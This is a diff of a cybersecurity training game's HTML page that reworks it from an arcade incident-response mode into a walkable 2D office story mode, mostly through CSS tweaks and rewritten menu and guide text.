@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>CODE//RED | Interactive Cyber Defense &amp; Story Campaign Game</title>
+<title>CODE//RED | Interactive 2D Cyber Adventure &amp; Story Simulator</title>
 <style>
   :root {
     --bg: #070508;
@@ -285,7 +285,7 @@
 
   .mapwrap {
     position: relative;
-    height: 310px;
+    height: 300px;
     background: #060407;
     border: 1px solid var(--borderbright);
     border-radius: 8px;
@@ -408,7 +408,6 @@
     color: var(--red);
   }
 
-  /* Story Campaign Cards */
   .storygrid {
     display: grid;
     grid-template-columns: repeat(4, 1fr);
@@ -454,8 +453,8 @@
   }
 
   .charavatar {
-    width: 54px;
-    height: 54px;
+    width: 56px;
+    height: 56px;
     border-radius: 8px;
     background: #070508;
     border: 1px solid var(--cyan);
@@ -463,7 +462,7 @@
   }
 
   .charname {
-    font-size: 17px;
+    font-size: 18px;
     font-weight: 800;
     color: #fff;
   }
@@ -495,7 +494,7 @@
     border: 1px solid var(--cyan);
     color: #fff;
     border-radius: 6px;
-    padding: 10px;
+    padding: 11px;
     font-family: var(--fontmono);
     font-size: 13px;
     font-weight: 800;
@@ -506,148 +505,6 @@
   .storycard:hover .storybtn {
     background: var(--cyan);
     color: #050305;
-  }
-
-  /* Quick Play Missions */
-  .filtergroup {
-    display: flex;
-    flex-wrap: wrap;
-    gap: 8px;
-  }
-
-  .filterbtn {
-    background: var(--panel2);
-    border: 1px solid var(--border);
-    color: var(--muted);
-    font-family: var(--fontmono);
-    font-size: 13px;
-    font-weight: 700;
-    padding: 8px 14px;
-    border-radius: 5px;
-    cursor: pointer;
-    transition: 0.2s;
-  }
-
-  .filterbtn.active, .filterbtn:hover {
-    border-color: var(--red);
-    color: #fff;
-    background: rgba(255, 42, 75, 0.18);
-  }
-
-  .missionsgrid {
-    display: grid;
-    grid-template-columns: repeat(3, 1fr);
-    gap: 18px;
-  }
-
-  @media (max-width: 1080px) {
-    .missionsgrid {
-      grid-template-columns: repeat(2, 1fr);
-    }
-  }
-
-  @media (max-width: 720px) {
-    .missionsgrid {
-      grid-template-columns: 1fr;
-    }
-  }
-
-  .missioncard {
-    background: var(--panel);
-    border: 1px solid var(--border);
-    border-radius: 10px;
-    padding: 20px;
-    display: flex;
-    flex-direction: column;
-    justify-content: space-between;
-    transition: transform 0.2s, border-color 0.2s, box-shadow 0.2s;
-    cursor: pointer;
-  }
-
-  .missioncard:hover {
-    transform: translateY(-3px);
-    border-color: var(--red);
-    box-shadow: 0 10px 28px rgba(255, 42, 75, 0.18);
-  }
-
-  .mtop {
-    display: flex;
-    justify-content: space-between;
-    align-items: center;
-    margin-bottom: 12px;
-  }
-
-  .mcode {
-    font-family: var(--fontmono);
-    font-size: 13px;
-    color: var(--amber);
-    font-weight: 800;
-  }
-
-  .mrank {
-    font-family: var(--fontmono);
-    font-size: 12px;
-    padding: 3px 9px;
-    border-radius: 4px;
-    background: rgba(255, 255, 255, 0.06);
-    color: var(--muted);
-  }
-
-  .mrank.cleared {
-    background: rgba(0, 255, 136, 0.14);
-    color: var(--green);
-    border: 1px solid rgba(0, 255, 136, 0.4);
-  }
-
-  .mtitle {
-    font-size: 21px;
-    font-weight: 800;
-    margin-bottom: 8px;
-    color: #fff;
-  }
-
-  .mdesc {
-    font-size: 15px;
-    color: var(--muted);
-    line-height: 1.5;
-    margin-bottom: 16px;
-  }
-
-  .mtags {
-    display: flex;
-    flex-wrap: wrap;
-    gap: 8px;
-    margin-bottom: 18px;
-  }
-
-  .mtag {
-    font-family: var(--fontmono);
-    font-size: 12px;
-    padding: 4px 9px;
-    border-radius: 4px;
-    background: rgba(255, 42, 75, 0.12);
-    border: 1px solid rgba(255, 42, 75, 0.34);
-    color: #ffadc0;
-  }
-
-  .launchbtn {
-    width: 100%;
-    background: linear-gradient(90deg, #b81430, #ff2a4b);
-    color: #fff;
-    border: none;
-    border-radius: 6px;
-    padding: 12px;
-    font-family: var(--fontmono);
-    font-size: 14px;
-    font-weight: 800;
-    letter-spacing: 1px;
-    cursor: pointer;
-    transition: 0.2s;
-  }
-
-  .launchbtn:hover {
-    filter: brightness(1.15);
-    box-shadow: 0 0 18px var(--redglow);
   }
 
   /* Secondary Tabs */
@@ -747,57 +604,29 @@
     margin-bottom: 8px;
   }
 
-  /* Active Gameplay & Story Radio Bar */
+  .mtitle {
+    font-size: 20px;
+    font-weight: 800;
+    margin-bottom: 8px;
+    color: #fff;
+  }
+
+  .mdesc {
+    font-size: 15px;
+    color: var(--muted);
+    line-height: 1.5;
+  }
+
+  /* Walkable 2D Office Adventure View */
   .hidden {
     display: none !important;
   }
 
-  .radiobar {
-    background: linear-gradient(90deg, rgba(0, 229, 255, 0.14), rgba(16, 11, 16, 0.96));
-    border: 1px solid var(--cyan);
-    border-radius: 10px;
-    padding: 14px 18px;
-    margin-bottom: 16px;
-    display: flex;
-    align-items: center;
-    gap: 16px;
-  }
-
-  .radioportrait {
-    width: 64px;
-    height: 64px;
-    border-radius: 8px;
-    border: 2px solid var(--cyan);
-    background: #060407;
-    flex-shrink: 0;
-  }
-
-  .radiocontent {
-    flex: 1;
-  }
-
-  .radiospeaker {
-    font-family: var(--fontmono);
-    font-size: 13px;
-    font-weight: 800;
-    color: var(--cyan);
-    margin-bottom: 4px;
-    display: flex;
-    align-items: center;
-    gap: 10px;
-  }
-
-  .radioline {
-    font-size: 16px;
-    color: #fff;
-    line-height: 1.45;
-  }
-
   .hudbar {
     display: grid;
-    grid-template-columns: 1.4fr 1fr 1fr 0.8fr;
+    grid-template-columns: 1.4fr 1fr 1fr 0.9fr;
     gap: 14px;
-    margin-bottom: 16px;
+    margin-bottom: 14px;
   }
 
   @media (max-width: 900px) {
@@ -810,12 +639,12 @@
     background: var(--panel);
     border: 1px solid var(--borderbright);
     border-radius: 8px;
-    padding: 14px 16px;
+    padding: 12px 16px;
   }
 
   .hudlbl {
     font-family: var(--fontmono);
-    font-size: 12px;
+    font-size: 11px;
     color: var(--muted);
     margin-bottom: 4px;
     letter-spacing: 0.8px;
@@ -823,12 +652,12 @@
 
   .hudval {
     font-family: var(--fontmono);
-    font-size: 22px;
+    font-size: 20px;
     font-weight: 800;
   }
 
   .integritytrack {
-    height: 10px;
+    height: 9px;
     background: #1f0d14;
     border-radius: 5px;
     overflow: hidden;
@@ -843,11 +672,11 @@
   }
 
   .objectivebanner {
-    background: linear-gradient(90deg, rgba(255, 42, 75, 0.2), rgba(16, 11, 16, 0.96));
+    background: linear-gradient(90deg, rgba(255, 42, 75, 0.22), rgba(16, 11, 16, 0.96));
     border: 1px solid var(--red);
     border-radius: 8px;
-    padding: 14px 18px;
-    margin-bottom: 18px;
+    padding: 13px 18px;
+    margin-bottom: 14px;
     display: flex;
     justify-content: space-between;
     align-items: center;
@@ -867,211 +696,136 @@
     margin-right: 8px;
   }
 
-  .playgrid {
-    display: grid;
-    grid-template-columns: 1.2fr 1fr;
-    gap: 18px;
-    margin-bottom: 18px;
-  }
-
-  @media (max-width: 980px) {
-    .playgrid {
-      grid-template-columns: 1fr;
-    }
-  }
-
-  .topocanvaswrap {
+  .arenawrap {
     position: relative;
-    height: 400px;
     background: #060407;
-    border: 1px solid var(--borderbright);
-    border-radius: 8px;
+    border: 2px solid var(--borderbright);
+    border-radius: 10px;
     overflow: hidden;
+    margin-bottom: 14px;
   }
 
-  #topocanvas {
+  #officecanvas {
     width: 100%;
-    height: 100%;
+    height: 490px;
     display: block;
-    cursor: crosshair;
+    cursor: pointer;
   }
 
-  .selectednodebar {
+  .controlsbar {
     display: flex;
     justify-content: space-between;
     align-items: center;
-    margin-top: 12px;
-    padding: 12px 14px;
     background: var(--panel2);
     border: 1px solid var(--border);
-    border-radius: 6px;
-    font-family: var(--fontmono);
-    font-size: 14px;
+    border-radius: 8px;
+    padding: 12px 16px;
     flex-wrap: wrap;
-    gap: 8px;
+    gap: 12px;
   }
 
-  .tabrow {
-    display: flex;
-    gap: 8px;
-    margin-bottom: 12px;
-    flex-wrap: wrap;
-  }
-
-  .tabbtn {
-    background: var(--panel2);
-    border: 1px solid var(--border);
-    color: var(--muted);
+  .keyhints {
     font-family: var(--fontmono);
     font-size: 13px;
-    font-weight: 700;
-    padding: 8px 13px;
-    border-radius: 5px;
-    cursor: pointer;
+    color: var(--muted);
   }
 
-  .tabbtn.active {
-    background: rgba(0, 229, 255, 0.14);
-    border-color: var(--cyan);
+  .keyhints strong {
     color: var(--cyan);
   }
 
-  .logconsole {
-    background: #050305;
-    border: 1px solid var(--border);
-    border-radius: 8px;
-    height: 354px;
-    padding: 14px;
-    overflow-y: auto;
+  .interactbtn {
+    background: linear-gradient(90deg, #0099b8, #00e5ff);
+    color: #050305;
+    border: none;
+    border-radius: 6px;
+    padding: 11px 22px;
     font-family: var(--fontmono);
     font-size: 14px;
-    line-height: 1.6;
-  }
-
-  .logline {
-    padding: 8px 10px;
-    border-bottom: 1px solid rgba(255, 255, 255, 0.05);
-    border-radius: 4px;
-    margin-bottom: 6px;
-  }
-
-  .logline.crit {
-    color: #ff94a6;
-    background: rgba(255, 42, 75, 0.1);
-  }
-
-  .logline.hinted {
-    border: 1px solid var(--amber);
-    background: rgba(255, 170, 0, 0.18);
-    color: #fff;
-  }
-
-  .logts {
-    color: var(--muted);
-    margin-right: 10px;
-  }
-
-  .dockgrid {
-    display: grid;
-    grid-template-columns: 1.4fr 1fr;
-    gap: 18px;
-  }
-
-  @media (max-width: 900px) {
-    .dockgrid {
-      grid-template-columns: 1fr;
-    }
-  }
-
-  .actionbtns {
-    display: grid;
-    grid-template-columns: repeat(2, 1fr);
-    gap: 12px;
-    margin-top: 12px;
-  }
-
-  .cmdbtn {
-    background: var(--panel2);
-    border: 1px solid var(--borderbright);
-    color: #fff;
-    padding: 14px;
-    border-radius: 7px;
-    font-family: var(--fontmono);
-    font-size: 14px;
-    font-weight: 800;
+    font-weight: 900;
     cursor: pointer;
-    text-align: left;
-    transition: 0.2s;
+    box-shadow: 0 0 16px rgba(0, 229, 255, 0.35);
+    transition: 0.18s;
   }
 
-  .cmdbtn:hover {
-    border-color: var(--red);
-    background: rgba(255, 42, 75, 0.18);
+  .interactbtn:hover {
+    transform: scale(1.03);
   }
 
-  .cmdbtn small {
-    display: block;
-    font-weight: 400;
-    font-size: 12px;
-    color: var(--muted);
+  /* RPG Script & Choice Overlay Modal */
+  .scriptoverlay {
+    position: absolute;
+    inset: 0;
+    background: rgba(5, 3, 6, 0.86);
+    backdrop-filter: blur(4px);
+    display: flex;
+    align-items: flex-end;
+    justify-content: center;
+    padding: 20px;
+    z-index: 20;
+  }
+
+  .dialoguebox {
+    background: var(--panel);
+    border: 2px solid var(--cyan);
+    border-radius: 10px;
+    max-width: 880px;
+    width: 100%;
+    padding: 20px;
+    box-shadow: 0 0 36px rgba(0, 229, 255, 0.25);
+  }
+
+  .dialoguetop {
+    display: flex;
+    gap: 16px;
+    align-items: flex-start;
+    margin-bottom: 16px;
+  }
+
+  .dialoguetext {
+    font-size: 16px;
+    line-height: 1.55;
+    color: #fff;
     margin-top: 4px;
   }
 
-  .abilitybtns {
-    display: grid;
-    grid-template-columns: repeat(3, 1fr);
-    gap: 10px;
-    margin-top: 12px;
-  }
-
-  .abbtn {
-    background: rgba(0, 229, 255, 0.1);
-    border: 1px solid rgba(0, 229, 255, 0.38);
-    color: var(--cyan);
-    padding: 12px 10px;
-    border-radius: 7px;
+  .logsnippet {
+    background: #050305;
+    border: 1px solid var(--borderbright);
+    border-radius: 6px;
+    padding: 10px 12px;
     font-family: var(--fontmono);
     font-size: 13px;
-    font-weight: 800;
-    cursor: pointer;
-    text-align: center;
-    transition: 0.2s;
+    color: #ff94a6;
+    margin-top: 10px;
   }
 
-  .abbtn:hover:not(:disabled) {
-    background: rgba(0, 229, 255, 0.22);
+  .choicelist {
+    display: grid;
+    grid-template-columns: 1fr;
+    gap: 10px;
+  }
+
+  .choicebtn {
+    background: var(--panel2);
+    border: 1px solid var(--borderbright);
     color: #fff;
-  }
-
-  .abbtn:disabled {
-    opacity: 0.35;
-    cursor: not-allowed;
-    border-color: var(--border);
-    color: var(--muted);
-  }
-
-  .feedbacktoast {
-    margin-top: 14px;
-    padding: 12px 16px;
-    border-radius: 6px;
+    padding: 13px 16px;
+    border-radius: 7px;
     font-family: var(--fontmono);
     font-size: 14px;
-    line-height: 1.45;
-    background: var(--panel2);
-    border-left: 4px solid var(--cyan);
-    color: var(--text);
+    font-weight: 700;
+    text-align: left;
+    cursor: pointer;
+    transition: 0.18s;
   }
 
-  .feedbacktoast.bad {
-    border-left-color: var(--red);
-    background: rgba(255, 42, 75, 0.14);
+  .choicebtn:hover {
+    border-color: var(--cyan);
+    background: rgba(0, 229, 255, 0.16);
   }
 
-  .feedbacktoast.good {
-    border-left-color: var(--green);
-    background: rgba(0, 255, 136, 0.12);
-  }
-
+  /* Debrief Modal */
   .modalbackdrop {
     position: fixed;
     inset: 0;
@@ -1162,18 +916,14 @@
 <div class="flashoverlay" id="flashoverlay"></div>
 
 <div class="tickerbar">
-  <div class="tickerbadge">LIVE SIEM FEED</div>
+  <div class="tickerbadge">LIVE SOC WORLD</div>
   <div class="tickertrack" id="tickertrack">
-    [ALERT 4091] ANOMALOUS KERBEROS TGT REQUEST ON ADDC01 &nbsp;//&nbsp;
-    [AWS CLOUDTRAIL] CONSOLELOGIN WITHOUT MFA FROM 185.220.101.44 &nbsp;//&nbsp;
-    [EDR TELEMETRY] ENCODED POWERSHELL SPAWNED BY WINWORD.EXE ON WEB01 &nbsp;//&nbsp;
-    [DNS SENSOR] HIGH ENTROPY TXT TUNNELING TO C2DROP.RU &nbsp;//&nbsp;
-    [FIREWALL EDGE] OUTBOUND S3 EXFIL SPIKE 4.8 GB DETECTED &nbsp;//&nbsp;
-    [ALERT 4091] ANOMALOUS KERBEROS TGT REQUEST ON ADDC01 &nbsp;//&nbsp;
-    [AWS CLOUDTRAIL] CONSOLELOGIN WITHOUT MFA FROM 185.220.101.44 &nbsp;//&nbsp;
-    [EDR TELEMETRY] ENCODED POWERSHELL SPAWNED BY WINWORD.EXE ON WEB01 &nbsp;//&nbsp;
-    [DNS SENSOR] HIGH ENTROPY TXT TUNNELING TO C2DROP.RU &nbsp;//&nbsp;
-    [FIREWALL EDGE] OUTBOUND S3 EXFIL SPIKE 4.8 GB DETECTED
+    [SOC FLOOR 04] OPERATIVES ON DUTY: MAYA LIN // MARCUS VANCE // ZARA COLE // DEVON BROOKS &nbsp;//&nbsp;
+    [SERVER VAULT] HIGH ALERT ACTIVE ACROSS WEB01 ADDC01 DBPROD AWSIAM EDGEFW &nbsp;//&nbsp;
+    [CONTROLS] WALK WITH WASD OR ARROW KEYS // CLICK ANYWHERE TO MOVE // PRESS E TO INTERACT &nbsp;//&nbsp;
+    [SOC FLOOR 04] OPERATIVES ON DUTY: MAYA LIN // MARCUS VANCE // ZARA COLE // DEVON BROOKS &nbsp;//&nbsp;
+    [SERVER VAULT] HIGH ALERT ACTIVE ACROSS WEB01 ADDC01 DBPROD AWSIAM EDGEFW &nbsp;//&nbsp;
+    [CONTROLS] WALK WITH WASD OR ARROW KEYS // CLICK ANYWHERE TO MOVE // PRESS E TO INTERACT
   </div>
 </div>
 
@@ -1185,26 +935,24 @@
   <div class="headerright">
     <div class="defconpill" id="defconpill">
       <span class="pulsedot"></span>
-      <span id="defcontext">CONDITION 2 // HIGH ALERT</span>
+      <span id="defcontext">CONDITION 2 // SOC HQ</span>
     </div>
     <button class="btnicon" id="soundtoggle">SFX: ON</button>
     <button class="btnicon" id="voicetoggle">VOICE: ON</button>
-    <button class="btnicon hidden" id="abortbtn">EXIT MISSION</button>
+    <button class="btnicon hidden" id="abortbtn">EXIT STORY</button>
   </div>
 </header>
 
 <div class="navtabsbar" id="navtabsbar">
-  <button class="navtab active" data-view="command">COMMAND CENTER</button>
-  <button class="navtab" data-view="story">STORY CAMPAIGNS (4)</button>
+  <button class="navtab active" data-view="command">STORY CAMPAIGNS (4)</button>
   <button class="navtab" data-view="intel">LIVE THREAT INTEL</button>
   <button class="navtab" data-view="matrix">ATTACK MATRIX</button>
-  <button class="navtab" data-view="manual">FIELD MANUAL</button>
+  <button class="navtab" data-view="manual">CONTROLS &amp; GUIDE</button>
 </div>
 
 <div class="container">
 
   <div id="lobbyview">
-
     <div id="tabcommand">
       <div class="herogrid">
         <div class="card">
@@ -1214,16 +962,16 @@
             <div class="mapstats">
               <span>ACTIVE C2 NODES: 14</span>
               <span>PACKETS INTERCEPTED: <strong id="pktcount" style="color:#fff">1,408</strong></span>
-              <span style="color:var(--green)">BUILT FOR EVERYONE // FREE</span>
+              <span style="color:var(--green)">2D OFFICE ADVENTURE // FREE</span>
             </div>
           </div>
         </div>
 
         <div class="card briefbox">
-          <h1>Live Enterprise Breach &amp; Story Command</h1>
-          <p>Play through 4 character driven cyber defense campaigns or jump straight into rapid incident response drills. Zap incoming attack packets on the live network map, read real logs, and contain breaches.</p>
+          <h1>Walkable 2D Cyber Story Mode</h1>
+          <p>Pick one of 4 operatives and physically walk around SOC Headquarters and the Server Vault. Talk to coworkers, make branching dialogue choices, dodge malware sparks, and contain live breaches.</p>
           <div class="certstrip">
-            <span class="certpill">4 STORY CAMPAIGNS</span>
+            <span class="certpill">WASD / CLICK TO WALK</span>
             <span class="certpill">SEC+ SY0 801</span>
             <span class="certpill">CYSA+ CS0 004</span>
             <span class="certpill">PENTEST+ PT0 003</span>
@@ -1231,45 +979,25 @@
           </div>
           <div class="statrow">
             <div class="statbox">
-              <div class="statval" id="clearedstat">0 / 10</div>
-              <div class="statlbl">OPS COMPLETED</div>
+              <div class="statval" id="clearedstat">0 / 4</div>
+              <div class="statlbl">CAMPAIGNS CLEARED</div>
             </div>
             <div class="statbox">
               <div class="statval" id="srankstat">0</div>
               <div class="statlbl">S RANKS EARNED</div>
             </div>
             <div class="statbox">
-              <div class="statval" style="color:var(--cyan)">ARCADE</div>
-              <div class="statlbl">CLICK TO ZAP PKTS</div>
+              <div class="statval" style="color:var(--cyan)">4 MIN</div>
+              <div class="statlbl">PER STORY ARC</div>
             </div>
           </div>
         </div>
       </div>
 
       <div class="sectionhead">
-        <div class="sectiontitle">FEATURED STORY CAMPAIGNS // 4 OPERATIVES &amp; EXAM TRACKS</div>
+        <div class="sectiontitle">CHOOSE YOUR CHARACTER // PLAYABLE 2D OFFICE CAMPAIGNS</div>
       </div>
       <div class="storygrid" id="storygridmain"></div>
-
-      <div class="sectionhead">
-        <div class="sectiontitle">RAPID BREACH SCENARIOS // FILTER BY TRACK</div>
-        <div class="filtergroup" id="filtergroup">
-          <button class="filterbtn active" data-filter="ALL">ALL SCENARIOS (6)</button>
-          <button class="filterbtn" data-filter="SEC+">SEC+ SY0 801</button>
-          <button class="filterbtn" data-filter="CYSA+">CYSA+ CS0 004</button>
-          <button class="filterbtn" data-filter="PENTEST+">PENTEST+ PT0 003</button>
-          <button class="filterbtn" data-filter="AWS">AWS CCP</button>
-        </div>
-      </div>
-
-      <div class="missionsgrid" id="missionsgrid"></div>
-    </div>
-
-    <div id="tabstory" class="hidden">
-      <div class="sectionhead">
-        <div class="sectiontitle">SELECT YOUR OPERATIVE // FULL VOICE &amp; RADIO COMMS CAMPAIGNS</div>
-      </div>
-      <div class="storygrid" id="storygridtab"></div>
     </div>
 
     <div id="tabintel" class="hidden">
@@ -1295,18 +1023,14 @@
         </div>
 
         <div class="card">
-          <div class="sectiontitle" style="margin-bottom:14px">HIGH PRIORITY TARGETED PROTOCOLS</div>
+          <div class="sectiontitle" style="margin-bottom:14px">SOC FLOOR &amp; SERVER VAULT STATIONS</div>
           <div class="matrixcard" style="margin-bottom:12px">
-            <div class="matrixtactic">TCP 445 // INTERNAL SMB</div>
-            <div class="matrixdesc">Used for lateral encryption spread between compromised endpoints and Active Directory controllers.</div>
-          </div>
-          <div class="matrixcard" style="margin-bottom:12px">
-            <div class="matrixtactic">UDP 53 // DNS TXT TUNNELING</div>
-            <div class="matrixdesc">Encodes stolen database archives into high entropy subdomain queries to bypass outbound firewall rules.</div>
+            <div class="matrixtactic">COMMAND DESK &amp; SIEM WALL</div>
+            <div class="matrixdesc">Walk up to your coworkers on the main SOC floor to get live incident briefings and choose response tactics.</div>
           </div>
           <div class="matrixcard">
-            <div class="matrixtactic">HTTPS 443 // CLOUD IAM API</div>
-            <div class="matrixdesc">Abused via leaked access keys and stolen OAuth refresh tokens for silent S3 bucket exfiltration.</div>
+            <div class="matrixtactic">HIGH SECURITY SERVER VAULT</div>
+            <div class="matrixdesc">Sprint past patrolling malware sparks to reach WEB01, ADDC01, DBPROD, AWSIAM, and EDGEFW racks.</div>
           </div>
         </div>
       </div>
@@ -1314,85 +1038,62 @@
 
     <div id="tabmatrix" class="hidden">
       <div class="sectionhead">
-        <div class="sectiontitle">ADVERSARY TACTICS &amp; TECHNIQUES COVERED ACROSS MISSIONS</div>
+        <div class="sectiontitle">ADVERSARY TACTICS &amp; EXAM DOMAINS IN STORY MODE</div>
       </div>
       <div class="matrixgrid">
         <div class="matrixcard">
-          <div class="matrixtactic">T1566 // INITIAL ACCESS</div>
-          <div class="matrixtech">Phishing &amp; Edge Exploits</div>
-          <div class="matrixdesc">Practiced in The Night Shift and Red Team Override via weaponized documents and unauthenticated web RCE.</div>
+          <div class="matrixtactic">SEC+ SY0 801 // THE NIGHT SHIFT</div>
+          <div class="matrixtech">Maya Lin (Tier 1 SOC Analyst)</div>
+          <div class="matrixdesc">Defend Metro General Hospital from a 2 AM phishing dropper, isolate Active Directory, and block C2 beacons.</div>
         </div>
         <div class="matrixcard">
-          <div class="matrixtactic">T1059 // EXECUTION</div>
-          <div class="matrixtech">Command &amp; Scripting Interpreters</div>
-          <div class="matrixdesc">Spot encoded PowerShell payloads, interactive reverse shells, and unsigned vendor update binaries in the Process Tree tab.</div>
+          <div class="matrixtactic">CYSA+ CS0 004 // GHOST IN THE SIEM</div>
+          <div class="matrixtech">Marcus Vance (Lead Threat Hunter)</div>
+          <div class="matrixdesc">Hunt down a sleeper APT abusing stolen OAuth tokens and rogue mail forwarding rules across the enterprise.</div>
         </div>
         <div class="matrixcard">
-          <div class="matrixtactic">T1078 // PRIVILEGE ESCALATION</div>
-          <div class="matrixtech">Valid Cloud Accounts &amp; Tokens</div>
-          <div class="matrixdesc">Investigate CloudTrail logs in Cloudfall and Ghost in the SIEM to revoke compromised keys before mass data loss.</div>
+          <div class="matrixtactic">PENTEST+ PT0 003 // RED TEAM OVERRIDE</div>
+          <div class="matrixtech">Zara Cole (Purple Team Lead)</div>
+          <div class="matrixdesc">Flip from offense to emergency defense when a real zero day RCE hits your staging web server and SQL database.</div>
         </div>
         <div class="matrixcard">
-          <div class="matrixtactic">T1021 // LATERAL MOVEMENT</div>
-          <div class="matrixtech">Remote SMB &amp; Internal Pivots</div>
-          <div class="matrixdesc">Use network topology alerts to quarantine infected servers before ransomware reaches ADDC01 or DBPROD.</div>
-        </div>
-        <div class="matrixcard">
-          <div class="matrixtactic">T1195 // SUPPLY CHAIN</div>
-          <div class="matrixtech">Compromised Software Packages</div>
-          <div class="matrixdesc">Identify SHA256 hash mismatches on third party mail gateway updates and sever downstream service principals.</div>
-        </div>
-        <div class="matrixcard">
-          <div class="matrixtactic">T1048 // EXFILTRATION</div>
-          <div class="matrixtech">Alternative Protocol &amp; DNS Tunneling</div>
-          <div class="matrixdesc">Detect covert UDP 53 data streams and unauthorized SMTP forwarding rules at the perimeter firewall.</div>
+          <div class="matrixtactic">AWS CCP // CLOUDFALL</div>
+          <div class="matrixtech">Devon Brooks (Cloud Ops Engineer)</div>
+          <div class="matrixdesc">Stop a Friday afternoon cloud breach caused by leaked IAM keys and massive S3 bucket exfiltration.</div>
         </div>
       </div>
     </div>
 
     <div id="tabmanual" class="hidden">
       <div class="sectionhead">
-        <div class="sectiontitle">HOW TO PLAY // 60 SECOND ARCADE &amp; INCIDENT BRIEFING</div>
+        <div class="sectiontitle">HOW TO PLAY // WALKABLE 2D OFFICE CONTROLS</div>
       </div>
       <div class="manualgrid">
         <div class="card">
-          <div class="stepnum">STEP 01 // ZAP INCOMING ATTACK PACKETS</div>
-          <div class="mtitle">Defend the Live Cables</div>
-          <p class="mdesc">Red attacker packets travel along network cables toward your servers. Click directly on the moving red packets on the map to zap them out of the air for bonus integrity!</p>
+          <div class="stepnum">STEP 01 // MOVE YOUR CHARACTER</div>
+          <div class="mtitle">WASD, Arrows, or Click</div>
+          <p class="mdesc">Use WASD or Arrow Keys on your keyboard—or simply click/tap anywhere on the office floor—to walk your character around the building.</p>
         </div>
         <div class="card">
-          <div class="stepnum">STEP 02 // TARGET THE COMPROMISED NODE</div>
-          <div class="mtitle">Click the Pulsing Server</div>
-          <p class="mdesc">Check SIEM Alerts, Process Tree, Network &amp; DNS, or CloudTrail logs, then click the pulsing server node (such as WEB01, ADDC01, or AWSIAM) on the map.</p>
+          <div class="stepnum">STEP 02 // TALK &amp; CHOOSE ANSWERS</div>
+          <div class="mtitle">Press E or Click Interact</div>
+          <p class="mdesc">Walk up to the glowing yellow objective marker (a coworker or server rack) and press E or click Interact to read the script and pick your answer.</p>
         </div>
         <div class="card">
-          <div class="stepnum">STEP 03 // CONTAIN THE BREACH</div>
-          <div class="mtitle">Run Countermeasures</div>
-          <p class="mdesc">Execute Quarantine Host, Kill Rogue Process, Block C2 Egress, or Revoke IAM Key from your dock—or trigger Packet Freeze and Deep Scan when under pressure.</p>
+          <div class="stepnum">STEP 03 // DODGE MALWARE SPARKS</div>
+          <div class="mtitle">Watch Out in the Vault</div>
+          <p class="mdesc">Red malware sparks patrol the Server Vault floor. Touching one drains 10% Network Integrity, so time your sprint between server racks!</p>
         </div>
       </div>
     </div>
-
   </div>
 
-  <!-- ACTIVE GAMEPLAY VIEW -->
+  <!-- ACTIVE 2D OFFICE GAMEPLAY VIEW -->
   <div id="gameview" class="hidden">
-
-    <div class="radiobar hidden" id="radiobar">
-      <canvas class="radioportrait" id="radioportrait" width="64" height="64"></canvas>
-      <div class="radiocontent">
-        <div class="radiospeaker">
-          <span id="radiospeakername">MAYA LIN // TIER 1 SOC ANALYST</span>
-          <span style="color:var(--amber);font-size:11px">[ENCRYPTED RADIO COMMS]</span>
-        </div>
-        <div class="radioline" id="radioline">Incoming breach telemetry detected on perimeter edge.</div>
-      </div>
-    </div>
-
     <div class="hudbar">
       <div class="hudbox">
-        <div class="hudlbl">ACTIVE OPERATION</div>
-        <div class="hudval" id="hudtitle" style="font-size:17px;color:#fff">RANSOMWARE OUTBREAK</div>
+        <div class="hudlbl">OPERATIVE &amp; CAMPAIGN</div>
+        <div class="hudval" id="hudtitle" style="font-size:16px;color:#fff">MAYA LIN // THE NIGHT SHIFT</div>
       </div>
       <div class="hudbox">
         <div class="hudlbl">NETWORK INTEGRITY</div>
@@ -1400,89 +1101,46 @@
         <div class="integritytrack"><div class="integrityfill" id="integrityfill"></div></div>
       </div>
       <div class="hudbox">
-        <div class="hudlbl">CONTAINMENT CLOCK</div>
-        <div class="hudval" id="hudtimer" style="color:var(--amber)">02:00</div>
+        <div class="hudlbl">MISSION CLOCK</div>
+        <div class="hudval" id="hudtimer" style="color:var(--amber)">04:00</div>
       </div>
       <div class="hudbox">
-        <div class="hudlbl">STAGE</div>
-        <div class="hudval" id="hudphase" style="color:var(--cyan)">1 / 3</div>
+        <div class="hudlbl">STORY CHAPTER</div>
+        <div class="hudval" id="hudphase" style="color:var(--cyan)">1 / 5</div>
       </div>
     </div>
 
     <div class="objectivebanner">
-      <div class="objtext"><span id="objbadge">STAGE 1 OBJECTIVE:</span><span id="objdesc" style="color:#fff">Inspect telemetry and contain the entry point.</span></div>
-      <div style="font-family:var(--fontmono);font-size:12px;color:var(--cyan)">ARCADE TIP: CLICK MOVING RED PACKETS TO ZAP THEM (+2% HP)</div>
+      <div class="objtext"><span id="objbadge">CURRENT QUEST:</span><span id="objdesc" style="color:#fff">Walk to Director Vance at the Command Desk.</span></div>
+      <div style="font-family:var(--fontmono);font-size:12px;color:var(--cyan)">WASD / ARROWS / CLICK FLOOR TO WALK &middot; PRESS E TO INTERACT</div>
     </div>
 
-    <div class="playgrid">
-      <div class="card">
-        <div class="sectiontitle" style="margin-bottom:10px">INTERACTIVE NETWORK DEFENSE ARENA</div>
-        <div class="topocanvaswrap">
-          <canvas id="topocanvas"></canvas>
-        </div>
-        <div class="selectednodebar">
-          <span>TARGETED NODE: <strong id="selectednodelbl" style="color:var(--cyan)">NONE SELECTED</strong></span>
-          <span>PACKETS ZAPPED: <strong id="zappedlbl" style="color:var(--amber)">0</strong></span>
-          <span id="nodestatuslbl" style="color:var(--muted)">CLICK SERVER OR RED PACKET</span>
-        </div>
-      </div>
+    <div class="arenawrap">
+      <canvas id="officecanvas"></canvas>
 
-      <div class="card">
-        <div class="sectiontitle" style="margin-bottom:10px">MULTI SYSTEM TELEMETRY CONSOLE</div>
-        <div class="tabrow" id="tabrow">
-          <button class="tabbtn active" data-tab="siem">SIEM ALERTS</button>
-          <button class="tabbtn" data-tab="proc">PROCESS TREE</button>
-          <button class="tabbtn" data-tab="net">NETWORK &amp; DNS</button>
-          <button class="tabbtn" data-tab="cloud">CLOUDTRAIL &amp; IAM</button>
+      <!-- RPG DIALOGUE & CHOICE POPUP -->
+      <div class="scriptoverlay hidden" id="scriptoverlay">
+        <div class="dialoguebox">
+          <div class="dialoguetop">
+            <canvas class="charavatar" id="dialogportrait" width="64" height="64"></canvas>
+            <div style="flex:1">
+              <div style="font-family:var(--fontmono);font-size:13px;font-weight:800;color:var(--cyan)" id="dialogspeaker">DIRECTOR VANCE // CISO</div>
